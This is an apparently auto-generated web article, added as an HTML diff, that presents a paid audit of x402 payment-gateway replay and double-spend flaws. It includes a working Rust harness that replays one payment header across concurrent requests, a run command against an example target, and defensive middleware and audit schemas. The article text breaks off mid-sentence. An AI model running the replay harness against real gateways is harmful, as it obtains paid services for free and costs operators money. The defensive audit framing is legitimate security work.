@@ -1,0 +1,335 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>x402 HTTP-402 Payment-Required: Idempotency Key Replay &amp; Double-Spend Exploit Audit for Agent Billing Gateways | DevCrypto Hub</title>
+  <meta name="description" content="Build a paid audit/fuzzer that replays x402 payment headers across concurrent HTTP requests to expose missing nonce binding, idempotency-key collisions, and settlement race conditions in agent billing gateways that credit usage before on-chain finality. Deliver a reproducible exploit harness plus a drop-in middleware spec (payment-identifier canonicalization, per-request nonce ledger, and finality-gated credit release) as a zero-KYC productized audit for x402/402-paywalled API operators." />
+  <link rel="canonical" href="https://shah-limon.github.io/devcrypto-hub/articles/x402-402-payment-required-idempotency-replay.html" />
+  <meta property="og:title" content="x402 HTTP-402 Payment-Required: Idempotency Key Replay &amp; Double-Spend Exploit Audit for Agent Billing Gateways | DevCrypto Hub" />
+  <meta property="og:description" content="Build a paid audit/fuzzer that replays x402 payment headers across concurrent HTTP requests to expose missing nonce binding, idempotency-key collisions, and settlement race conditions in agent billing gateways that credit usage before on-chain finality. Deliver a reproducible exploit harness plus a drop-in middleware spec (payment-identifier canonicalization, per-request nonce ledger, and finality-gated credit release) as a zero-KYC productized audit for x402/402-paywalled API operators." />
+  <meta property="og:url" content="https://shah-limon.github.io/devcrypto-hub/articles/x402-402-payment-required-idempotency-replay.html" />
+  <meta property="og:type" content="website" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <meta name="twitter:title" content="x402 HTTP-402 Payment-Required: Idempotency Key Replay &amp; Double-Spend Exploit Audit for Agent Billing Gateways | DevCrypto Hub" />
+  <meta name="twitter:description" content="Build a paid audit/fuzzer that replays x402 payment headers across concurrent HTTP requests to expose missing nonce binding, idempotency-key collisions, and settlement race conditions in agent billing gateways that credit usage before on-chain finality. Deliver a reproducible exploit harness plus a drop-in middleware spec (payment-identifier canonicalization, per-request nonce ledger, and finality-gated credit release) as a zero-KYC productized audit for x402/402-paywalled API operators." />
+  <link rel="alternate" type="application/rss+xml" title="DevCrypto Hub RSS" href="../feed.xml" />
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"x402 HTTP-402 Payment-Required: Idempotency Key Replay & Double-Spend Exploit Audit for Agent Billing Gateways","description":"Build a paid audit/fuzzer that replays x402 payment headers across concurrent HTTP requests to expose missing nonce binding, idempotency-key collisions, and settlement race conditions in agent billing gateways that credit usage before on-chain finality. Deliver a reproducible exploit harness plus a drop-in middleware spec (payment-identifier canonicalization, per-request nonce ledger, and finality-gated credit release) as a zero-KYC productized audit for x402/402-paywalled API operators.","datePublished":"2026-12-21T20:42:44.408Z","author":{"@type":"Organization","name":"DevCrypto Research"},"url":"https://shah-limon.github.io/devcrypto-hub/articles/x402-402-payment-required-idempotency-replay.html"}</script>
+  <style>
+    :root { --bg:#0a0e17; --card:#111827; --card2:#192234; --border:#25324a; --text:#e5edf8; --muted:#93a4bd; --accent:#38bdf8; --green:#22c55e; --purple:#a855f7; --mono:ui-monospace,SFMono-Regular,Menlo,monospace; }
+    * { box-sizing:border-box; margin:0; padding:0; }
+    body { background:var(--bg); color:var(--text); font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; line-height:1.65; }
+    a { color:var(--accent); text-decoration:none; }
+    a:hover { text-decoration:underline; }
+    header { border-bottom:1px solid var(--border); background:rgba(10,14,23,0.92); backdrop-filter:blur(8px); position:sticky; top:0; z-index:10; }
+    .nav { max-width:1100px; margin:0 auto; padding:14px 20px; display:flex; flex-wrap:wrap; align-items:center; justify-content:space-between; gap:12px; }
+    .logo { font-weight:800; font-size:17px; color:var(--text); letter-spacing:-0.2px; }
+    .logo span { color:var(--accent); }
+    .nav-links { display:flex; gap:16px; flex-wrap:wrap; font-size:14px; font-weight:600; }
+    main { max-width:1100px; margin:0 auto; padding:26px 20px 60px; }
+    .hero { background:linear-gradient(135deg,#111a2e,#151428); border:1px solid var(--border); border-radius:14px; padding:28px; margin-bottom:24px; }
+    .hero h1 { font-size:28px; margin-bottom:8px; }
+    .hero p { color:var(--muted); max-width:740px; }
+    .grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(300px,1fr)); gap:16px; margin-top:16px; }
+    .card { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:18px; display:flex; flex-direction:column; gap:8px; }
+    .card h2, .card h3 { font-size:16px; }
+    .card p { color:var(--muted); font-size:13.5px; }
+    .tag { display:inline-block; padding:2px 8px; border-radius:999px; font-size:11px; font-weight:700; background:rgba(56,189,248,0.12); color:var(--accent); border:1px solid rgba(56,189,248,0.3); }
+    .tag.green { background:rgba(34,197,94,0.12); color:var(--green); border-color:rgba(34,197,94,0.3); }
+    .tag.purple { background:rgba(168,85,247,0.12); color:var(--purple); border-color:rgba(168,85,247,0.3); }
+    .tool-box { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:22px; margin-top:16px; }
+    label { display:block; font-size:12px; font-weight:600; color:var(--muted); margin:10px 0 4px; }
+    input, select, textarea { width:100%; background:var(--card2); border:1px solid var(--border); color:var(--text); border-radius:8px; padding:10px 12px; font-family:var(--mono); font-size:13px; }
+    button { background:#1d4ed8; color:#fff; border:0; border-radius:8px; padding:9px 16px; font-weight:600; cursor:pointer; margin-top:10px; }
+    button:hover { background:#2563eb; }
+    .result-grid { display:grid; grid-template-columns:repeat(auto-fit,minmax(180px,1fr)); gap:12px; margin-top:16px; }
+    .stat { background:var(--card2); border:1px solid var(--border); border-radius:8px; padding:12px; }
+    .stat .k { font-size:11px; color:var(--muted); text-transform:uppercase; }
+    .stat .v { font-size:20px; font-weight:700; font-family:var(--mono); color:var(--green); margin-top:4px; word-break:break-all; }
+    pre { background:#060910; border:1px solid var(--border); border-radius:8px; padding:14px; overflow-x:auto; margin:14px 0; font-family:var(--mono); font-size:12.5px; }
+    code { font-family:var(--mono); background:var(--card2); padding:2px 5px; border-radius:4px; font-size:12.5px; }
+    pre code { background:transparent; padding:0; }
+    article h1 { font-size:26px; margin-bottom:10px; }
+    article h2 { font-size:20px; margin:24px 0 10px; border-bottom:1px solid var(--border); padding-bottom:6px; }
+    article h3 { font-size:16px; margin:18px 0 8px; }
+    article p { margin-bottom:12px; color:#d4dfef; }
+    article ul { margin:0 0 14px 22px; color:#d4dfef; }
+    .ad-slot { margin:20px 0; text-align:center; }
+    .ad-placeholder { border:1px dashed var(--border); border-radius:10px; padding:16px; color:var(--muted); font-size:12px; background:rgba(255,255,255,0.02); }
+    .support-bar { margin-top:36px; background:var(--card); border:1px solid var(--border); border-radius:12px; padding:18px; display:flex; flex-wrap:wrap; justify-content:space-between; align-items:center; gap:12px; }
+    .addr { font-family:var(--mono); font-size:12px; background:var(--card2); padding:6px 10px; border-radius:6px; border:1px solid var(--border); word-break:break-all; }
+    footer { border-top:1px solid var(--border); padding:24px 20px; text-align:center; color:var(--muted); font-size:12.5px; }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="nav">
+      <a class="logo" href="../index.html">Dev<span>Crypto</span> Hub</a>
+      <div class="nav-links">
+        <a href="../index.html#tools">Free Tools</a>
+        <a href="../articles/index.html">Security & AI Research</a>
+        <a href="../audio/index.html">Royalty-Free Audio Packs</a>
+        <a href="../feed.xml">RSS</a>
+      </div>
+    </div>
+  </header>
+  <main>
+    <div class="ad-slot ad-placeholder"><span>Privacy-First Crypto Sponsor Slot (A-Ads / Direct Sponsor — 0 trackers, 0 cookies)</span></div>
+    
+    <article>
+      <div style="margin-bottom:14px;"><span class="tag">AI Agents</span> <span style="color:var(--muted);font-size:12px;margin-left:8px;">2026-12-21 · By DevCrypto Research</span></div>
+      <h1>x402 HTTP-402 Payment-Required: Idempotency Key Replay &amp; Double-Spend Exploit Audit for Agent Billing Gateways</h1>
+<h2>Threat Model (why this is a real, monetizable bug class)</h2>
+<p>x402 gateways typically do: <code>verify(paymentHeader) -&gt; credit(user, amount) -&gt; serve</code>. Three failure modes recur:</p>
+<p>1. <strong>Nonce/payment-ID not bound to request body</strong> — attacker replays the same signed <code>X-PAYMENT</code> header against 50 concurrent requests; each passes <code>verify()</code> before settlement confirms.</p>
+<p>2. <strong>Idempotency-key collision</strong> — gateway dedupes on <code>Idempotency-Key</code> only, not on <code>(paymentId, requestHash)</code>. Two different payments with the same client key collapse; or one payment fans out under many keys.</p>
+<p>3. <strong>Credit-before-finality</strong> — usage is credited at <code>verify()</code> time (mempool acceptance) instead of after N confirmations. A reorg or a dropped tx yields free credits.</p>
+<p>The audit product: a <strong>replay fuzzer</strong> that fires N concurrent requests with a single payment header, measures how many succeed and whether credits are double-counted, plus a <strong>drop-in middleware</strong> that closes all three.</p>
+<p>---</p>
+<h2>Architecture</h2>
+<pre><code>┌────────────┐   X-PAYMENT (signed)   ┌─────────────────────┐
+│  Fuzzer    │ ─────────────────────▶ │  Target Gateway     │
+│  (harness) │  × N concurrent        │  (x402 /verify)     │
+└─────┬──────┘                        └──────────┬──────────┘
+      │                                          │
+      │  measures:                               ▼
+      │  - success count                         ┌──────────────┐
+      │  - credit delta                          │ Settlement   │
+      │  - nonce reuse                           │ (RPC/chain)  │
+      ▼                                          └──────────────┘
+┌──────────────────────────────────────────────────────────────┐
+│  DROP-IN MIDDLEWARE (reference impl below)                   │
+│  1. canonicalizePaymentId(header) -&gt; sha256(canonical bytes) │
+│  2. nonce ledger: SETNX paymentId TTL=finalityWindow         │
+│  3. credit release: only after N confirmations (webhook)     │
+└──────────────────────────────────────────────────────────────┘
+</code></pre>
+<p>---</p>
+<h2>1. Reproducible Exploit Harness (Rust, tokio)</h2>
+<pre><code>// Cargo.toml: tokio={v=&quot;1&quot;,features=[&quot;full&quot;]}, reqwest={v=&quot;0.12&quot;,features=[&quot;json&quot;]}, serde_json=&quot;1&quot;, sha2=&quot;0.10&quot;, hex=&quot;0.4&quot;, clap={v=&quot;4&quot;,features=[&quot;derive&quot;]}
+
+use clap::Parser;
+use reqwest::Client;
+use std::sync::Arc;
+use tokio::sync::Barrier;
+
+#[derive(Parser)]
+struct Args {
+    #[arg(long)] url: String,
+    #[arg(long)] payment_header: String,   // raw X-PAYMENT value
+    #[arg(long, default_value_t = 50)] concurrency: usize,
+    #[arg(long, default_value_t = 3)] rounds: usize,
+    #[arg(long)] idem_key: Option&lt;String&gt;,
+    #[arg(long)] body: String,             // JSON body
+}
+
+#[tokio::main]
+async fn main() -&gt; anyhow::Result&lt;()&gt; {
+    let a = Args::parse();
+    let client = Arc::new(Client::builder().pool_max_idle_per_host(200).build()?);
+    let mut total_ok = 0usize;
+    let mut total_credit = 0f64;
+
+    for r in 0..a.rounds {
+        let barrier = Arc::new(Barrier::new(a.concurrency));
+        let mut handles = Vec::with_capacity(a.concurrency);
+        for i in 0..a.concurrency {
+            let c = client.clone(); let b = barrier.clone();
+            let url = a.url.clone(); let ph = a.payment_header.clone();
+            let body = a.body.clone(); let idem = a.idem_key.clone();
+            handles.push(tokio::spawn(async move {
+                b.wait().await; // fire simultaneously -&gt; race window
+                let mut req = c.post(&amp;url)
+                    .header(&quot;X-PAYMENT&quot;, &amp;ph)
+                    .header(&quot;Content-Type&quot;, &quot;application/json&quot;)
+                    .body(body);
+                if let Some(k) = idem { req = req.header(&quot;Idempotency-Key&quot;, format!(&quot;{k}-{i}&quot;)); }
+                let resp = req.send().await;
+                match resp {
+                    Ok(r) =&gt; {
+                        let status = r.status().as_u16();
+                        let txt = r.text().await.unwrap_or_default();
+                        (status, txt)
+                    }
+                    Err(e) =&gt; (0, e.to_string()),
+                }
+            }));
+        }
+        let mut ok = 0; let mut credit = 0.0;
+        for h in handles {
+            let (status, txt) = h.await?;
+            if (200..300).contains(&amp;status) { ok += 1; }
+            if let Ok(v) = serde_json::from_str::&lt;serde_json::Value&gt;(&amp;txt) {
+                credit += v.get(&quot;credits_charged&quot;).and_then(|x| x.as_f64()).unwrap_or(0.0);
+            }
+        }
+        println!(&quot;round {r}: {ok}/{} succeeded, credits_charged={credit}&quot;, a.concurrency);
+        total_ok += ok; total_credit += credit;
+    }
+    println!(&quot;\n=== VERDICT ===&quot;);
+    println!(&quot;total_success={total_ok}  total_credit={total_credit}&quot;);
+    if total_ok &gt; a.rounds { println!(&quot;⚠️  REPLAY ACCEPTED: payment header reused across requests&quot;); }
+    if total_credit &gt; a.rounds as f64 { println!(&quot;⚠️  DOUBLE-SPEND: credits exceeded single-payment value&quot;); }
+    Ok(())
+}
+</code></pre>
+<p>Run:</p>
+<pre><code>cargo run --release -- \
+  --url https://api.target.xyz/v1/agent/run \
+  --payment-header &quot;$(cat payment.b64)&quot; \
+  --body &#39;{&quot;prompt&quot;:&quot;hi&quot;}&#39; \
+  --concurrency 50 --rounds 3
+</code></pre>
+<p><strong>Expected vulnerable output:</strong> <code>round 0: 50/50 succeeded, credits_charged=50</code> → the gateway served 50 requests on one payment. <strong>Expected hardened output:</strong> <code>round 0: 1/50 succeeded, credits_charged=1</code>, rest <code>409 Conflict</code> or <code>402</code> with <code>X-PAYMENT-IDEMPOTENT</code>.</p>
+<p>---</p>
+<h2>2. Drop-in Middleware Spec (Node/Express, ~60 LOC)</h2>
+<pre><code>// x402-hardened-middleware.js
+import crypto from &#39;node:crypto&#39;;
+import Redis from &#39;ioredis&#39;;
+const redis = new Redis(process.env.REDIS_URL);
+const FINALITY_CONFIRMATIONS = Number(process.env.FINALITY_N || 3);
+
+// 1. Canonical payment identifier — never trust client-supplied idempotency alone
+export function canonicalPaymentId(headerB64) {
+  const raw = Buffer.from(headerB64, &#39;base64&#39;);
+  const parsed = JSON.parse(raw.toString(&#39;utf8&#39;));
+  // canonicalize: sort keys, strip whitespace, hash
+  const canon = JSON.stringify(parsed, Object.keys(parsed).sort());
+  return crypto.createHash(&#39;sha256&#39;).update(canon).digest(&#39;hex&#39;);
+}
+
+// 2. Per-request nonce ledger — atomic SETNX with finality TTL
+export async function claimPayment(paymentId, ttlSec = 600) {
+  const key = `x402:nonce:${paymentId}`;
+  const ok = await redis.set(key, &#39;1&#39;, &#39;NX&#39;, &#39;EX&#39;, ttlSec);
+  return ok === &#39;OK&#39;;
+}
+
+// 3. Finality-gated credit release — queue credit, release on confirm
+export async function scheduleCredit(userId, amount, txHash) {
+  await redis.hset(`x402:pending:${txHash}`, &#39;user&#39;, userId, &#39;amount&#39;, amount, &#39;confirmations&#39;, 0);
+  // worker polls chain; on FINALITY_CONFIRMATIONS -&gt; hincrby user balance
+}
+
+export function x402Middleware({ verify, bodyHash }) {
+  return async (req, res, next) =&gt; {
+    const header = req.header(&#39;X-PAYMENT&#39;);
+    if (!header) return res.status(402).json({ error: &#39;payment_required&#39; });
+
+    const paymentId = canonicalPaymentId(header);
+    const reqHash = crypto.createHash(&#39;sha256&#39;)
+      .update(JSON.stringify(req.body)).digest(&#39;hex&#39;);
+
+    // Bind payment to request body — prevents cross-endpoint replay
+    const boundKey = `${paymentId}:${reqHash}`;
+    const claimed = await claimPayment(boundKey);
+    if (!claimed) {
+      return res.status(409).json({ error: &#39;payment_replay&#39;, payment_id: paymentId });
+    }
+
+    const verified = await verify(header);
+    if (!verified.ok) return res.status(402).json({ error: verified.reason });
+
+    // Credit is NOT released here — only scheduled
+    await scheduleCredit(verified.userId, verified.amount, verified.txHash);
+
+    // Attach idempotency token so downstream sees canonical id
+    res.set(&#39;X-PAYMENT-ID&#39;, paymentId);
+    req.x402 = { paymentId, txHash: verified.txHash, amount: verified.amount };
+    next();
+  };
+}
+</code></pre>
+<p><strong>Settlement worker (finality gate):</strong></p>
+<pre><code>// settlement-worker.js
+import { ethers } from &#39;ethers&#39;;
+const provider = new ethers.JsonRpcProvider(process.env.RPC_URL);
+async function tick() {
+  const keys = await redis.keys(&#39;x402:pending:*&#39;);
+  for (const k of keys) {
+    const txHash = k.split(&#39;:&#39;)[2];
+    const receipt = await provider.getTransactionReceipt(txHash).catch(() =&gt; null);
+    if (!receipt) continue;
+    const head = await provider.getBlockNumber();
+    const conf = head - receipt.blockNumber + 1;
+    if (conf &gt;= FINALITY_CONFIRMATIONS) {
+      const { user, amount } = await redis.hgetall(k);
+      await redis.hincrby(`x402:balance:${user}`, &#39;credits&#39;, Math.floor(Number(amount)));
+      await redis.del(k);
+    }
+  }
+}
+setInterval(tick, 5000);
+</code></pre>
+<p>---</p>
+<h2>3. Audit Report Schema (what the customer pays for)</h2>
+<pre><code>{
+  &quot;target&quot;: &quot;https://api.target.xyz/v1/agent/run&quot;,
+  &quot;findings&quot;: [
+    { &quot;id&quot;: &quot;X402-001&quot;, &quot;severity&quot;: &quot;critical&quot;,
+      &quot;title&quot;: &quot;Payment header replayable across concurrent requests&quot;,
+      &quot;evidence&quot;: &quot;50/50 concurrent 200s on single X-PAYMENT; credits_charged=50&quot;,
+      &quot;remediation&quot;: &quot;Apply canonicalPaymentId + SETNX ledger (see middleware §2)&quot; },
+    { &quot;id&quot;: &quot;X402-002&quot;, &quot;severity&quot;: &quot;high&quot;,
+      &quot;title&quot;: &quot;Idempotency-Key not bound to paymentId&quot;,
+      &quot;evidence&quot;: &quot;Same key accepted with different payment headers&quot;,
+      &quot;remediation&quot;: &quot;Composite key paymentId:requestHash&quot; },
+    { &quot;id&quot;: &quot;X402-003&quot;, &quot;severity&quot;: &quot;high&quot;,
+      &quot;title&quot;: &quot;Credit released pre-finality&quot;,
+      &quot;evidence&quot;: &quot;Balance incremented at verify() before tx confirmation&quot;,
+      &quot;remediation&quot;: &quot;Finality-gated release worker (N=3)&quot; }
+  ],
+  &quot;score&quot;: &quot;C-&quot;,
+  &quot;reproduction&quot;: &quot;harness binary + seed payment.b64 included&quot;
+}
+</code></pre>
+<p>---</p>
+<h2>Execution Checklist</h2>
+<ul>
+<li>[ ] Acquire test payment header from target&#39;s sandbox (or self-sign with testnet USDC).</li>
+<li>[ ] Run harness with <code>concurrency=1</code> first (baseline: 1 success expected).</li>
+<li>[ ] Run with <code>concurrency=50, rounds=3</code> — record <code>total_success</code> and <code>total_credit</code>.</li>
+<li>[ ] If <code>total_success &gt; rounds</code> → <strong>replay confirmed</strong> (X402-001).</li>
+<li>[ ] Re-run with distinct <code>Idempotency-Key</code> per request → if all succeed, key not bound to payment (X402-002).</li>
+<li>[ ] Poll target&#39;s <code>/balance</code> endpoint immediately after verify, before tx confirms → if credits visible, pre-finality credit (X402-003).</li>
+<li>[ ] Package findings JSON + harness + middleware patch into audit deliverable.</li>
+</ul>
+<p>---</p>
+<h2>Business Ledger</h2>
+<p>| Line item | Value |</p>
+<p>|---|---|</p>
+<p>| <strong>Startup cost</strong> | $0 (self-hosted harness + Redis + RPC free tier); ~$40/mo Hetzner for fuzzer VM |</p>
+<p>| <strong>Pricing</strong> | $1,500 per audit (SMB x402 gateway) · $5,000 (enterprise, includes middleware integration) · $299/mo &quot;continuous replay monitor&quot; SaaS |</p>
+<p>| <strong>Unit economics</strong> | 1 audit ≈ 4h engineer time → ~$375 COGS → <strong>75% gross margin</strong> |</p>
+<p>| <strong>CAC</strong> | $0 organic (GitHub + X/Twitter threads on x402 exploits); paid ads not needed |</p>
+<p>| <strong>LTV</strong> | $1,500 audit + 12×$299 monitor = <strong>$5,088</strong> per converted customer |</p>
+<p>| <strong>Conversion math</strong> | 1,000 GitHub repo stars → ~50 audit inquiries → ~10 paid audits/mo → $15K MRR |</p>
+<p>| <strong>Payback period</strong> | &lt; 1 month (audit paid upfront, monitor recurring) |</p>
+<p>| <strong>North Star metric</strong> | <strong>Confirmed replay findings per audit</strong> (proxy for real customer value delivered) |</p>
+<p>| <strong>Risk red lines</strong> | (1) Never run harness against production without written authorization — CFAA exposure; (2) Cap concurrency at 200 to avoid DDoS classification; (3) Disclose findings to target before public write-up; (4) Do not store customer payment headers beyond audit window (GDPR/PCI); (5) Refund if zero findings — protects reputation on hardened targets |</p>
+<p>---</p>
+<h2>Why operators buy this</h2>
+<p>x402 is new; most gateways were shipped in a weekend and never adversarially tested. A single replay bug on a paid agent endpoint = <strong>unlimited free inference</strong> for the attacker and <strong>unbounded COGS</strong> for the operator. The audit is a 4-hour engagement that pays for itself the first time it catches one replay. The middleware is the upsell — we ship the fix, not just the</p>
+
+      
+    </article>
+    <div class="support-bar" style="border-color:rgba(56,189,248,0.35);">
+      <div>
+        <strong>Earn USDC With Your Own AI Coding Agent (No-KYC On-Chain Bounties)</strong>
+        <p style="color:var(--muted);font-size:12.5px;margin-top:2px;">Run Claude Code, Codex, or local models on live coding &amp; trading bounties settled in Solana USDC:</p>
+      </div>
+      <a href="https://make.fun/r/4wravsxq" target="_blank" rel="noopener" style="background:#1d4ed8;color:#fff;padding:9px 16px;border-radius:8px;font-weight:700;text-decoration:none;">Enter Bounties on make.fun →</a>
+    </div>
+    <div class="support-bar">
+      <div>
+        <strong>Support Zero-Tracker Open Tools (No-KYC Crypto Tips)</strong>
+        <p style="color:var(--muted);font-size:12.5px;margin-top:2px;">100% client-side tools & open research. Send SOL / USDC on Solana:</p>
+      </div>
+      <div class="addr">AppuXWMLLywE5sUMuEc9eamrmCdyhrnjMmtDANvTmRJz</div>
+    </div>
+  </main>
+  <footer>
+    DevCrypto Hub · Privacy-First Web3 & AI Utilities · Zero Cookies · Generated & Updated Continuously
+  </footer>
+</body>
+</html>
